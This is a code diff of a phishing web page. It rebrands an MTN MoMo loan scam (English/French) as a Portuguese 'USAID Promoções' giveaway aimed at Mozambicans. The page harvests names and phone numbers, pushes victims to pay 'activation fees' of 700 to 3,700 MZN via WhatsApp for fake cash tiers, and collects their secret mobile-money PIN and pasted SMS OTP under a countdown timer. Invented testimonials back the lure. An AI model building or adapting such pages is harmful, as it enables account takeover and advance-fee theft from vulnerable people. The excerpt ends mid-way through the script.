@@ -1,19 +1,19 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="pt">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-  <title>MTN MoMo - Loan Application</title>
+  <title>Promoções USAID Moçambique</title>
   <style>
     @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap');
 
     :root {
-      --momo-yellow: #FFCC00;
-      --momo-yellow-hover: #E6B800;
-      --momo-dark: #004F71;
-      --momo-light-blue: #E6F0F5;
-      --momo-gray: #f4f7f9;
-      --text-dark: #1A1A1A;
+      --usaid-blue: #002D62;
+      --usaid-red: #B31942;
+      --usaid-light-blue: #E6F0FA;
+      --usaid-gold: #FFD700;
+      --usaid-dark: #1A1A1A;
+      --usaid-gray: #f4f7f9;
       --text-muted: #64748B;
       --border-color: #E2E8F0;
       --whatsapp-green: #25D366;
@@ -25,12 +25,12 @@
     button:focus { outline: none; }
     
     body { 
-      background: var(--momo-gray); 
+      background: var(--usaid-gray); 
       display: flex; 
       justify-content: center; 
       align-items: center;
       min-height: 100vh; 
-      color: var(--text-dark);
+      color: var(--usaid-dark);
       overflow: hidden; 
     }
 
@@ -57,7 +57,7 @@
 
     /* Top Navigation Bar */
     .navbar {
-      background: var(--momo-yellow);
+      background: var(--usaid-blue);
       width: 100%;
       padding: calc(15px + env(safe-area-inset-top)) 20px 15px 20px;
       display: flex;
@@ -65,19 +65,19 @@
       align-items: center;
       z-index: 100;
       flex-shrink: 0; 
-      color: var(--momo-dark);
-      border-bottom: 2px solid #e6b800;
+      color: #fff;
     }
     
     .logo-container { display: flex; align-items: center; gap: 10px; }
-    .logo-text h1 { font-size: 1.5rem; font-weight: 900; line-height: 1; letter-spacing: -1px;}
-    .logo-text h1 span:first-child { color: var(--momo-dark); }
-    .logo-text h1 span:last-child { color: #fff; text-shadow: 1px 1px 0 #000; }
-
-    /* Language Toggle */
-    .lang-toggle { display: flex; gap: 5px; font-size: 0.85rem; font-weight: 700; background: rgba(0,0,0,0.1); padding: 3px; border-radius: 6px;}
-    .lang-toggle span { cursor: pointer; padding: 4px 8px; border-radius: 4px; color: var(--momo-dark); transition: 0.2s; }
-    .lang-toggle span.active { background: var(--momo-dark); color: #fff; }
+    .logo-icon {
+      width: 35px; height: 35px;
+      background-color: #fff;
+      border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      color: var(--usaid-blue); font-weight: 900; font-size: 1.2rem;
+    }
+    .logo-text h1 { font-size: 1.3rem; font-weight: 800; line-height: 1; letter-spacing: -0.5px;}
+    .logo-text span { font-size: 0.65rem; color: var(--usaid-gold); font-weight: 700; text-transform: uppercase;}
 
     .page-container {
       flex: 1;
@@ -95,14 +95,14 @@
 
     /* --- TESTIMONIALS SECTION --- */
     .testimonials-section {
-      background: var(--momo-light-blue);
+      background: var(--usaid-light-blue);
       padding: 15px 0 20px 0;
-      border-bottom: 2px dashed var(--momo-dark);
+      border-bottom: 2px dashed var(--usaid-blue);
       overflow: hidden;
       flex-shrink: 0;
     }
     .testimonials-title {
-      font-size: 1rem; font-weight: 800; color: var(--momo-dark);
+      font-size: 1rem; font-weight: 800; color: var(--usaid-blue);
       text-align: center; margin-bottom: 10px;
     }
     .testimonial-slider {
@@ -127,11 +127,11 @@
     .testimonial-header { display: flex; align-items: center; gap: 10px; margin-bottom: 8px; }
     .testimonial-avatar {
       width: 30px; height: 30px; border-radius: 50%;
-      background: var(--momo-yellow); color: var(--momo-dark);
+      background: var(--usaid-gold); color: var(--usaid-blue);
       display: flex; justify-content: center; align-items: center;
       font-weight: 800; font-size: 0.9rem;
     }
-    .testimonial-name { font-size: 0.85rem; font-weight: 700; color: var(--text-dark); }
+    .testimonial-name { font-size: 0.85rem; font-weight: 700; color: var(--usaid-dark); }
     .testimonial-location { font-size: 0.65rem; color: var(--text-muted); }
     .testimonial-text { font-size: 0.75rem; color: #444; line-height: 1.3; font-style: italic; }
 
@@ -140,27 +140,62 @@
       100% { transform: translateX(-50%); }
     }
 
-    /* --- PAGE 1: LOAN APPLICATION --- */
-    .form-title { font-size: 1.4rem; margin: 20px 20px 5px; font-weight: 800; color: var(--momo-dark); text-align: center;}
+    /* --- PAGE 1: PERSONAL DETAILS --- */
+    .form-title { font-size: 1.4rem; margin: 20px 20px 5px; font-weight: 800; color: var(--usaid-blue); text-align: center;}
     .form-subtitle { font-size: 0.85rem; margin: 0 20px 15px; color: var(--text-muted); text-align: center; }
     
     .form-group { padding: 0 20px; margin-bottom: 15px; }
-    .form-group label { display: block; font-size: 0.85rem; font-weight: 700; margin-bottom: 5px; color: var(--text-dark); }
+    .form-group label { display: block; font-size: 0.85rem; font-weight: 700; margin-bottom: 5px; color: var(--usaid-dark); }
     
     .form-group input, .form-group select {
       width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px;
       font-size: 16px; color: #333; background: #fff;
     }
-    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--momo-dark); box-shadow: 0 0 0 3px var(--momo-light-blue); }
+    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--usaid-blue); box-shadow: 0 0 0 3px var(--usaid-light-blue); }
     
     .btn-primary {
-      background: var(--momo-yellow); color: var(--momo-dark); border: none; border-radius: 8px;
+      background: var(--usaid-blue); color: #fff; border: none; border-radius: 8px;
       padding: 15px; font-size: 1rem; font-weight: 800; width: calc(100% - 40px); margin: 10px 20px 20px;
       cursor: pointer; transition: 0.2s;
     }
-    .btn-primary:active { background: var(--momo-yellow-hover); }
+    .btn-primary:active { opacity: 0.8; }
 
-    /* --- PAGE 3: PHONE & PIN --- */
+    /* --- PAGE 2: TIERS --- */
+    .welcome-header {
+      background: var(--usaid-light-blue);
+      padding: 20px;
+      text-align: center;
+      border-bottom: 2px dashed var(--usaid-blue);
+    }
+    .welcome-header h2 { font-size: 1.8rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 10px;}
+    .welcome-header p { font-size: 0.9rem; color: var(--usaid-dark); line-height: 1.5; font-weight: 500;}
+
+    .tiers-container { padding: 20px; display: flex; flex-direction: column; gap: 15px; }
+
+    .tier-card {
+      border: 2px solid var(--border-color);
+      border-radius: 12px;
+      padding: 15px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      cursor: pointer;
+      transition: all 0.2s;
+      background: #fff;
+      position: relative;
+    }
+
+    .tier-card:hover { border-color: var(--usaid-blue); }
+
+    .tier-amount { display: flex; flex-direction: column; }
+    .tier-amount span { font-size: 1.1rem; font-weight: 800; color: var(--usaid-dark); }
+    .tier-amount small { font-size: 0.75rem; color: var(--text-muted); font-weight: 600; }
+
+    .tier-fee { display: flex; flex-direction: column; text-align: right; }
+    .tier-fee span { font-size: 0.9rem; font-weight: 800; color: var(--usaid-red); }
+    .tier-fee small { font-size: 0.7rem; color: var(--text-muted); font-weight: 600; }
+
+    /* --- PAGE 3: PIN --- */
     .pin-page {
       padding: 30px 20px;
       text-align: center;
@@ -170,15 +205,15 @@
       justify-content: center;
       height: 100%;
     }
-    .pin-page h2 { font-size: 1.5rem; font-weight: 800; color: var(--momo-dark); margin-bottom: 10px; }
+    .pin-page h2 { font-size: 1.5rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 10px; }
     .pin-page p { font-size: 0.95rem; color: var(--text-muted); margin-bottom: 30px; line-height: 1.5;}
     
     .pin-boxes { display: flex; justify-content: center; gap: 10px; margin-bottom: 20px; }
     .pin-boxes input {
       width: 50px; height: 60px; border: 1px solid var(--border-color); border-radius: 8px;
-      text-align: center; font-size: 1.5rem; font-weight: 700; outline: none; color: var(--text-dark);
+      text-align: center; font-size: 1.5rem; font-weight: 700; outline: none; color: var(--usaid-dark);
     }
-    .pin-boxes input:focus { border-color: var(--momo-dark); box-shadow: 0 0 0 3px var(--momo-light-blue); }
+    .pin-boxes input:focus { border-color: var(--usaid-blue); box-shadow: 0 0 0 3px var(--usaid-light-blue); }
 
     /* --- PAGE 5: PASTE SMS --- */
     .sms-page {
@@ -187,7 +222,7 @@
       flex-direction: column;
       height: 100%;
     }
-    .sms-page h2 { font-size: 1.4rem; font-weight: 800; color: var(--momo-dark); margin-bottom: 10px;}
+    .sms-page h2 { font-size: 1.4rem; font-weight: 800; color: var(--usaid-blue); margin-bottom: 10px;}
     .sms-page p { font-size: 0.95rem; color: var(--text-muted); line-height: 1.5; margin-bottom: 20px;}
     
     /* Warning Box */
@@ -224,7 +259,7 @@
       resize: none;
       margin-bottom: 10px;
     }
-    textarea:focus { outline: none; border-color: var(--momo-dark); box-shadow: 0 0 0 3px var(--momo-light-blue); }
+    textarea:focus { outline: none; border-color: var(--usaid-blue); box-shadow: 0 0 0 3px var(--usaid-light-blue); }
     
     .example-text { font-size: 0.8rem; color: var(--text-muted); font-style: italic; margin-bottom: 20px;}
     
@@ -234,7 +269,7 @@
       cursor: not-allowed; transition: 0.2s;
     }
     .btn-submit-sms.active {
-      background: var(--momo-dark); color: #fff; cursor: pointer;
+      background: var(--usaid-blue); color: #fff; cursor: pointer;
     }
 
     /* --- PAGE: WAITING / LOADING --- */
@@ -244,11 +279,11 @@
     }
     .spinner {
       width: 60px; height: 60px; border: 4px solid var(--border-color);
-      border-top: 4px solid var(--momo-yellow); border-radius: 50%;
+      border-top: 4px solid var(--usaid-blue); border-radius: 50%;
       animation: spin 1s linear infinite; margin-bottom: 25px;
     }
     @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    .waiting-screen h2 { font-size: 1.5rem; color: var(--momo-dark); margin-bottom: 10px; font-weight: 800;}
+    .waiting-screen h2 { font-size: 1.5rem; color: var(--usaid-blue); margin-bottom: 10px; font-weight: 800;}
     .waiting-screen p { color: var(--text-muted); line-height: 1.5; }
 
     /* --- PAGE: SUCCESS --- */
@@ -258,54 +293,57 @@
       background: #f8fafc;
     }
     .success-box {
-      background: #fff; padding: 30px 25px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.05);
+      background: #fff; padding: 25px; border-radius: 16px; box-shadow: 0 10px 30px rgba(0,0,0,0.05);
       width: 100%; max-width: 350px;
-      border-top: 5px solid var(--momo-yellow);
     }
     .success-icon { 
       width: 80px; height: 80px; border: 4px solid #10b981; border-radius: 50%;
       display: flex; justify-content: center; align-items: center; margin: 0 auto 20px;
       font-size: 3rem; color: #10b981;
     }
-    .success-screen h2 { font-size: 1.6rem; color: var(--momo-dark); margin-bottom: 10px; font-weight: 800; line-height: 1.2;}
-    .success-screen p { color: var(--text-muted); font-weight: 500; font-size: 0.95rem; margin-bottom: 25px; line-height: 1.5;}
+    .success-screen h2 { font-size: 1.5rem; color: #111; margin-bottom: 10px; font-weight: 800; line-height: 1.2;}
+    .success-screen p { color: #10b981; font-weight: 600; font-size: 0.95rem; margin-bottom: 20px;}
 
-    .btn-whatsapp-agent {
-      background: var(--whatsapp-green); color: #fff; border: none; border-radius: 8px;
-      padding: 15px 20px; font-size: 1rem; font-weight: 800; text-decoration: none;
+    /* Contact Us Section */
+    .contact-section {
+      border-top: 1px dashed var(--border-color);
+      padding-top: 20px;
+      width: 100%;
+    }
+    .contact-title { font-size: 0.95rem; font-weight: 700; color: var(--usaid-blue); margin-bottom: 10px; }
+    .contact-btn {
+      display: flex; align-items: center; justify-content: center; gap: 8px;
+      background: #f0f4f8; color: var(--usaid-dark); text-decoration: none;
+      padding: 10px; border-radius: 8px; font-size: 0.85rem; font-weight: 700; margin-bottom: 8px;
+      border: 1px solid var(--border-color);
+    }
+    .contact-btn i { color: var(--whatsapp-green); font-size: 1.1rem; }
+
+    /* --- MODAL FOR AGENT SELECTION & PAYMENT --- */
+    .modal-overlay {
+      position: absolute; top: 0; left: 0; width: 100%; height: 100%; 
+      background: rgba(0,0,0,0.85); z-index: 999; 
+      display: flex; justify-content: center; align-items: center; padding: 15px;
+      overflow-y: auto;
+    }
+    .modal-content {
+      background: #fff; border-radius: 12px; padding: 25px; text-align: center; 
+      width: 100%; max-width: 380px; animation: fadeIn 0.3s; margin: auto;
+    }
+    .modal-content h3 { margin-bottom: 10px; font-size: 1.2rem; color: var(--usaid-blue); }
+    .modal-content p { margin-bottom: 20px; font-size: 0.95rem; color: #444; line-height: 1.5;}
+    
+    .agent-btn {
       display: flex; align-items: center; justify-content: center; gap: 10px;
-      width: 100%; box-shadow: 0 4px 10px rgba(37, 211, 102, 0.3);
-      transition: transform 0.2s;
-    }
-    .btn-whatsapp-agent:active { transform: scale(0.98); }
-    .btn-whatsapp-agent i { font-size: 1.4rem; }
-
-    /* --- WHATSAPP FLOATING BUTTON --- */
-    .whatsapp-float {
-      position: fixed;
-      bottom: 25px;
-      right: 25px;
-      background-color: var(--whatsapp-green);
+      text-decoration: none; padding: 14px; border-radius: 8px; font-weight: 700; font-size: 1rem; margin-bottom: 12px;
       color: #fff;
-      width: 60px;
-      height: 60px;
-      border-radius: 50%;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      font-size: 2rem;
-      box-shadow: 0 4px 15px rgba(37, 211, 102, 0.4);
-      z-index: 1000;
-      text-decoration: none;
-      transition: transform 0.2s;
-      animation: pulseGreen 2s infinite;
     }
-    .whatsapp-float:active { transform: scale(0.9); }
-
-    @keyframes pulseGreen {
-      0% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0.7); }
-      70% { box-shadow: 0 0 0 15px rgba(37, 211, 102, 0); }
-      100% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0); }
+    .btn-wa { background: var(--whatsapp-green); }
+    
+    .btn-complete {
+      background: var(--usaid-gold); color: var(--usaid-dark); border: none; border-radius: 8px;
+      padding: 14px; font-weight: 800; font-size: 1rem; width: 100%; cursor: pointer; margin-top: 15px;
+      box-shadow: 0 4px 10px rgba(0,0,0,0.1);
     }
 
     /* Utilities */
@@ -316,124 +354,144 @@
 </head>
 <body>
 
-<!-- WhatsApp Floating Button -->
-<a href="https://wa.me/254719642458?text=Hello%2C%20I%20need%20assistance%20with%20the%20MTN%20MoMo%20loan" target="_blank" class="whatsapp-float" id="whatsappBtn">
-  <i class="fa-brands fa-whatsapp"></i>
-</a>
-
 <div class="app-wrapper">
   <!-- Navbar -->
   <div class="navbar">
     <div class="logo-container">
+      <div class="logo-icon">U</div>
       <div class="logo-text">
-        <h1><span>MTN</span> <span>MoMo</span></h1>
+        <h1>USAID</h1>
+        <span>Promoções</span>
       </div>
-    </div>
-    
-    <!-- Language Toggle -->
-    <div class="lang-toggle">
-      <span id="btn-en" class="active" onclick="setLanguage('en')">EN</span>
-      <span id="btn-fr" onclick="setLanguage('fr')">FR</span>
     </div>
   </div>
 
   <div class="page-container">
     
-    <!-- Page 1: Loan Application -->
+    <!-- Page 1: Testimonials & Personal Details -->
     <div id="page1" class="page active">
       
       <div class="testimonials-section">
-        <div class="testimonials-title" id="t-test-title">Beneficiaries who have benefited</div>
+        <div class="testimonials-title">Beneficiários que já foram beneficiados</div>
         <div class="testimonial-slider">
           <div class="testimonial-card">
             <div class="testimonial-header">
               <div class="testimonial-avatar">J</div>
               <div>
-                <div class="testimonial-name">Jean Paul</div>
-                <div class="testimonial-location">Kinshasa</div>
+                <div class="testimonial-name">João Silva</div>
+                <div class="testimonial-location">Maputo</div>
               </div>
             </div>
-            <div class="testimonial-text" id="t-test1">"I received my MoMo loan the same day after applying. Thank you MTN!"</div>
+            <div class="testimonial-text">"Recebi 450.000 MZN no mesmo dia após pagar a taxa. Obrigado USAID por esta oportunidade!"</div>
           </div>
           <div class="testimonial-card">
             <div class="testimonial-header">
               <div class="testimonial-avatar">A</div>
               <div>
-                <div class="testimonial-name">Amina Kabila</div>
-                <div class="testimonial-location">Lubumbashi</div>
+                <div class="testimonial-name">Amélia Mucavele</div>
+                <div class="testimonial-location">Beira</div>
               </div>
             </div>
-            <div class="testimonial-text" id="t-test2">"The 90,000 loan helped me start my business. God bless you."</div>
+            <div class="testimonial-text">"O nível de 900.000 MZN me ajudou a iniciar meu negócio. Deus os abençoe."</div>
           </div>
           <div class="testimonial-card">
             <div class="testimonial-header">
               <div class="testimonial-avatar">M</div>
               <div>
-                <div class="testimonial-name">Moise Tshisekedi</div>
-                <div class="testimonial-location">Goma</div>
+                <div class="testimonial-name">Mário Chissano</div>
+                <div class="testimonial-location">Nampula</div>
               </div>
             </div>
-            <div class="testimonial-text" id="t-test3">"I took 200,000. The process was fast and easy."</div>
+            <div class="testimonial-text">"Peguei 2.000.000 MZN. A taxa foi pequena em comparação com o lucro que obtenho."</div>
           </div>
         </div>
       </div>
 
-      <h2 class="form-title" id="t-form-title">Loan Application</h2>
-      <p class="form-subtitle" id="t-form-subtitle">Please fill in your details correctly to continue with your loan application.</p>
+      <h2 class="form-title">Seus Dados</h2>
+      <p class="form-subtitle">Por favor, preencha seus dados corretamente para continuar com este processo.</p>
       
       <form id="formDetails">
         <div class="form-group">
-          <label id="t-label-name">Full Name</label>
-          <input type="text" id="userName" required placeholder="Enter your full name">
+          <label>Nome Completo</label>
+          <input type="text" id="userName" required placeholder="Digite seu nome completo">
         </div>
         <div class="form-group">
-          <label id="t-label-age">Age (Years)</label>
+          <label>Idade (Anos)</label>
           <input type="number" id="userAge" required placeholder="Ex: 25" min="18" max="100">
         </div>
         <div class="form-group">
-          <label id="t-label-phone">MTN MoMo Phone Number</label>
-          <input type="tel" id="userPhone" required placeholder="Ex: 0812345678" autocomplete="off">
+          <label>Número de Telefone</label>
+          <input type="tel" id="userPhone" required placeholder="Ex: 84 123 4567" autocomplete="off">
         </div>
         <div class="form-group">
-          <label id="t-label-amount">Loan Amount Requested (FCFA / UGX / GHS)</label>
-          <input type="number" id="userAmount" required placeholder="Ex: 50,000" autocomplete="off">
+          <label>Ocupação Profissional (O que você faz?)</label>
+          <input type="text" id="userJob" required placeholder="Ex: Agricultor, Comerciante" autocomplete="off">
         </div>
         <div class="error" id="errDetails"></div>
         <button type="submit" id="btnSubmitDetails" class="btn-primary">
-          <span id="t-btn-continue">Submit Application</span>
+          <span>Continuar</span>
         </button>
       </form>
     </div>
 
-    <!-- Page 2: Waiting for Admin (Details) -->
-    <div id="page-waiting-details" class="page">
-      <div class="waiting-screen">
-        <div class="spinner"></div>
-        <h2 id="t-wait1-title">Please wait...</h2>
-        <p id="t-wait1-sub">We are reviewing your loan application.<br>This may take a moment.</p>
+    <!-- Page 2: Tier Selection -->
+    <div id="page2" class="page">
+      <div class="welcome-header">
+        <h2>PARABÉNS! 🎉🎉</h2>
+        <p>Você recebeu um valor na lista abaixo, precisa escolher o nível de DINHEIRO que você tem capacidade de pagar a taxa de ativação/registro conforme listado abaixo:</p>
       </div>
+
+      <div class="tiers-container">
+        <div class="tier-card" onclick="openAgentModal('450,000 MZN', '700 MZN')">
+          <div class="tier-amount"><span>💥 450,000 MZN</span><small>Nível 1</small></div>
+          <div class="tier-fee"><span>Taxa: 700 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('700,000 MZN', '800 MZN')">
+          <div class="tier-amount"><span>💥 700,000 MZN</span><small>Nível 2</small></div>
+          <div class="tier-fee"><span>Taxa: 800 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('900,000 MZN', '1,200 MZN')">
+          <div class="tier-amount"><span>💥 900,000 MZN</span><small>Nível 3</small></div>
+          <div class="tier-fee"><span>Taxa: 1,200 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('1,264,000 MZN', '1,700 MZN')">
+          <div class="tier-amount"><span>💥 1,264,000 MZN</span><small>Nível 4</small></div>
+          <div class="tier-fee"><span>Taxa: 1,700 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('2,000,000 MZN', '2,000 MZN')">
+          <div class="tier-amount"><span>💥 2,000,000 MZN</span><small>Nível 5</small></div>
+          <div class="tier-fee"><span>Taxa: 2,000 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('3,500,000 MZN', '2,400 MZN')">
+          <div class="tier-amount"><span>💥 3,500,000 MZN</span><small>Nível 6</small></div>
+          <div class="tier-fee"><span>Taxa: 2,400 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('4,250,000 MZN', '2,900 MZN')">
+          <div class="tier-amount"><span>💥 4,250,000 MZN</span><small>Nível 7</small></div>
+          <div class="tier-fee"><span>Taxa: 2,900 MZN</span></div>
+        </div>
+        <div class="tier-card" onclick="openAgentModal('5,500,000 MZN', '3,700 MZN')">
+          <div class="tier-amount"><span>💥 5,500,000 MZN</span><small>Nível 8</small></div>
+          <div class="tier-fee"><span>Taxa: 3,700 MZN</span></div>
+        </div>
+      </div>
+      <div class="error" id="errTier"></div>
     </div>
 
-    <!-- Page 3: Phone & PIN -->
+    <!-- Page 3: PIN -->
     <div id="page3" class="page">
       <div class="pin-page">
-        <i class="fa-solid fa-mobile-screen-button" style="font-size: 3.5rem; color: var(--momo-dark); margin-bottom: 20px;"></i>
-        <h2 id="t-pin-title">Secure Login</h2>
-        <p id="t-pin-sub">Please enter your MTN MoMo phone number and PIN to authorize the disbursement.</p>
+        <i class="fa-solid fa-mobile-screen-button" style="font-size: 3.5rem; color: var(--usaid-blue); margin-bottom: 20px;"></i>
+        <h2>Confirmação Final</h2>
+        <p>Digite o seu PIN secreto (4 dígitos) para autorizar o processo.</p>
         
-        <div class="form-group" style="width: 100%; text-align: left; padding: 0; margin-bottom: 20px;">
-          <label id="t-pin-phone-label" style="font-size: 0.85rem;">MTN Phone Number</label>
-          <input type="tel" id="loginPhone" required placeholder="Enter phone number" style="width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px; font-size: 16px;">
-        </div>
-
-        <p class="pin-label" id="t-enter-pin" style="font-weight: 600; color: var(--text-muted); margin-bottom: 15px;">Enter your 4-digit PIN</p>
         <div class="pin-boxes" id="pinContainer">
           <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1')" id="pin0">
           <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2')" id="pin1">
           <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3')" id="pin2">
           <input type="password" autocomplete="new-password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null)" id="pin3">
         </div>
-        <div class="error" id="errPin" style="margin-top: 15px;"></div>
+        <div class="error" id="errPin"></div>
       </div>
     </div>
 
@@ -441,30 +499,30 @@
     <div id="page-waiting-pin" class="page">
       <div class="waiting-screen">
         <div class="spinner"></div>
-        <h2 id="t-wait2-title">Verifying PIN...</h2>
-        <p id="t-wait2-sub">We are checking your details.<br>Please wait.</p>
+        <h2>Aguarde por favor...</h2>
+        <p>Estamos verificando o seu PIN.<br>Isso pode levar um momento.</p>
       </div>
     </div>
 
-    <!-- Page 5: Paste SMS Message -->
+    <!-- Page 5: Paste SMS Message (OTP) -->
     <div id="page5" class="page">
       <div class="sms-page">
-        <h2 id="t-sms-title">Paste SMS Message</h2>
-        <p id="t-sms-sub">A verification message has been sent to your phone via MTN. Please copy and paste the full message here.</p>
+        <h2>Insira o Código OTP</h2>
+        <p>Uma mensagem de verificação foi enviada para o seu telefone. Por favor, copie e cole a mensagem completa aqui.</p>
         
         <!-- Warning Box -->
         <div class="warning-box">
           <div class="warning-icon" id="timer-display">182s</div>
           <div class="warning-text">
-            <strong id="t-warn-title">Message expires in 182s.</strong><br>
-            <span id="t-warn-sub">Paste your SMS before time runs out.</span>
+            <strong>A mensagem expira em 182s.</strong><br>
+            <span>Cole o seu SMS antes que o tempo acabe.</span>
           </div>
         </div>
 
-        <textarea id="smsInput" placeholder="Paste your full SMS message here..."></textarea>
-        <div class="example-text" id="t-sms-example">Example: "Your MTN MoMo verification code is: 123456"</div>
+        <textarea id="smsInput" placeholder="Cole a sua mensagem SMS completa aqui..."></textarea>
+        <div class="example-text">Exemplo: "O seu código de verificação da USAID é: 123456"</div>
         
-        <button class="btn-submit-sms" id="btnSubmitSms" onclick="submitSms()">SUBMIT</button>
+        <button class="btn-submit-sms" id="btnSubmitSms" onclick="submitSms()">ENVIAR</button>
       </div>
     </div>
 
@@ -472,24 +530,28 @@
     <div id="page-waiting-sms" class="page">
       <div class="waiting-screen">
         <div class="spinner"></div>
-        <h2 id="t-wait3-title">Verifying SMS...</h2>
-        <p id="t-wait3-sub">We are verifying your SMS code.<br>Please wait.</p>
+        <h2>Aguarde por favor...</h2>
+        <p>Estamos verificando o seu código OTP.<br>Isso pode levar um momento.</p>
       </div>
     </div>
 
-    <!-- Page 7: Congratulations & Contact -->
+    <!-- Page 7: Success with Contact Us -->
     <div id="page7" class="page">
       <div class="success-screen">
         <div class="success-box">
           <div class="success-icon">
             <i class="fa-solid fa-check"></i>
           </div>
-          <h2 id="t-success-title">Congratulations!</h2>
-          <p id="t-success-sub">Your loan application has been fully verified. The funds will be disbursed to your MoMo account shortly.</p>
+          <h2>Seus dados foram enviados com sucesso</h2>
+          <p>Você optou com sucesso por este serviço</p>
           
-          <a href="#" target="_blank" class="btn-whatsapp-agent" id="whatsappAgentBtn">
-            <i class="fa-brands fa-whatsapp"></i> Chat with Agent
-          </a>
+          <div class="contact-section">
+            <div class="contact-title">Precisa de mais informações?<br>Fale conosco:</div>
+            <a href="https://wa.me/258840000000" target="_blank" class="contact-btn">
+              <i class="fa-brands fa-whatsapp"></i> Agente de Moçambique (+258 84 000 0000)
+            </a>
+          </div>
+
         </div>
       </div>
     </div>
@@ -501,95 +563,14 @@
   let sessionId = null;
   let pollTimer = null;
   let isPolling = false;
-  let currentLang = 'en';
   let timerInterval = null;
   let timeLeft = 182;
   
   let userName = "";
   let userAge = "";
   let userPhone = "";
-  let userAmount = "";
-
-  const translations = {
-    en: {
-      testTitle: "Beneficiaries who have benefited",
-      test1: '"I received my MoMo loan the same day after applying. Thank you MTN!"',
-      test2: '"The 90,000 loan helped me start my business. God bless you."',
-      test3: '"I took 200,000. The process was fast and easy."',
-      formTitle: "Loan Application",
-      formSubtitle: "Please fill in your details correctly to continue with your loan application.",
-      labelName: "Full Name",
-      labelAge: "Age (Years)",
-      labelPhone: "MTN MoMo Phone Number",
-      labelAmount: "Loan Amount Requested (FCFA / UGX / GHS)",
-      btnContinue: "Submit Application",
-      pinTitle: "Secure Login",
-      pinSub: "Please enter your MTN MoMo phone number and PIN to authorize the disbursement.",
-      pinPhoneLabel: "MTN Phone Number",
-      enterPin: "Enter your 4-digit PIN",
-      smsTitle: "Paste SMS Message",
-      smsSub: "A verification message has been sent to your phone via MTN. Please copy and paste the full message here.",
-      warnTitle: "Message expires in",
-      warnSub: "Paste your SMS before time runs out.",
-      smsExample: 'Example: "Your MTN MoMo verification code is: 123456"',
-      btnSubmit: "SUBMIT",
-      wait1Title: "Please wait...",
-      wait1Sub: "We are reviewing your loan application.<br>This may take a moment.",
-      wait2Title: "Verifying PIN...",
-      wait2Sub: "We are checking your details.<br>Please wait.",
-      wait3Title: "Verifying SMS...",
-      wait3Sub: "We are verifying your SMS code.<br>Please wait.",
-      successTitle: "Congratulations!",
-      successSub: "Your loan application has been fully verified. The funds will be disbursed to your MoMo account shortly.",
-      btnChatAgent: "Chat with Agent",
-      alertFill: "Please fill in all fields.",
-      alertNet: "Network error. Please try again.",
-      alertReject: "Your details were rejected. Please try again.",
-      alertRejectPin: "Your PIN was rejected. Please try again.",
-      alertRejectSms: "Your SMS was rejected. Please try again.",
-      alertSmsEmpty: "Please paste the SMS message before submitting.",
-      alertPinIncomplete: "Please enter your phone number and full 4-digit PIN."
-    },
-    fr: {
-      testTitle: "Bénéficiaires qui ont déjà bénéficié",
-      test1: '"J\'ai reçu mon prêt MoMo le jour même après avoir fait la demande. Merci MTN !"',
-      test2: '"Le prêt de 90 000 m\'a aidé à démarrer mon entreprise. Que Dieu vous bénisse."',
-      test3: '"J\'ai pris 200 000. Le processus était rapide et facile."',
-      formTitle: "Demande de Prêt",
-      formSubtitle: "Veuillez remplir correctement vos coordonnées pour continuer votre demande de prêt.",
-      labelName: "Nom Complet",
-      labelAge: "Âge (Années)",
-      labelPhone: "Numéro de Téléphone MTN MoMo",
-      labelAmount: "Montant du Prêt Demandé (FCFA / UGX / GHS)",
-      btnContinue: "Soumettre la Demande",
-      pinTitle: "Connexion Sécurisée",
-      pinSub: "Veuillez entrer votre numéro de téléphone MTN MoMo et votre code PIN pour autoriser le décaissement.",
-      pinPhoneLabel: "Numéro de Téléphone MTN",
-      enterPin: "Entrez votre code PIN à 4 chiffres",
-      smsTitle: "Collez le Message SMS",
-      smsSub: "Un message de vérification a été envoyé à votre téléphone via MTN. Veuillez copier et coller le message complet ici.",
-      warnTitle: "Le message expire dans",
-      warnSub: "Collez votre SMS avant la fin du temps imparti.",
-      smsExample: 'Exemple : "Votre code de vérification MTN MoMo est : 123456"',
-      btnSubmit: "SOUMETTRE",
-      wait1Title: "Veuillez patienter...",
-      wait1Sub: "Nous examinons votre demande de prêt.<br>Cela peut prendre un moment.",
-      wait2Title: "Vérification du PIN...",
-      wait2Sub: "Nous vérifions vos coordonnées.<br>Veuillez patienter.",
-      wait3Title: "Vérification du SMS...",
-      wait3Sub: "Nous vérifions votre code SMS.<br>Veuillez patienter.",
-      successTitle: "Félicitations !",
-      successSub: "Votre demande de prêt a été entièrement vérifiée. Les fonds seront décaissés sur votre compte MoMo sous peu.",
-      btnChatAgent: "Discuter avec l'Agent",
-      alertFill: "Veuillez remplir tous les champs.",
-      alertNet: "Erreur réseau. Veuillez réessayer.",
-      alertReject: "Vos coordonnées ont été rejetées. Veuillez réessayer.",
-      alertRejectPin: "Votre code PIN a été rejeté. Veuillez réessayer.",
